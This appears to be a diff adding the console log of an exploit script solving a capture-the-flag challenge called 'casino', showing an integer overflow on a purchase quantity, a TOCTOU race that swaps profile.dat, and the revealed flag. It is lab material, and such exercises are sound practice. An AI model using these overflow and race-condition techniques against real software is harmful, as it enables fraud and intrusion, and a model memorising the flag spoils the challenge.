@@ -1,0 +1,21 @@
+$ python3 exploit.py
+[*] Using qty=4995 for Office Supplies overflow
+[+] Starting local process './casino': pid 737
+[*] Phase 1: Buying Office Supplies with overflow qty...
+  You bought 4995x Office Supplies for $-2147117296. Cash: $2147117396
+[*] Phase 2: TOCTOU attack on reload()...
+  CHECK passed, swapping profile.dat NOW...
+  profile.dat swapped to malicious!
+  reload continued: . Contacting notary server to apply the record...
+[*] Phase 3: Opening vault...
+[*] Process './casino' stopped with exit code 0 (pid 737)
+  Profile applied: key=1 badge=1
+[ 1:slots  2:shop  3:work  4:profile  5:reload  6:vault  0:exit ]
+cash: $2147117396
+>  .-----------------.
+ |   SECURE VAULT  |
+ '-----------------'
+VAULT OPEN. The house's one true secret:
+HKU{0v3rfl0w_th3_pr1c3_r4c3_th3_f1l3}
+
+[+] FLAG FOUND!
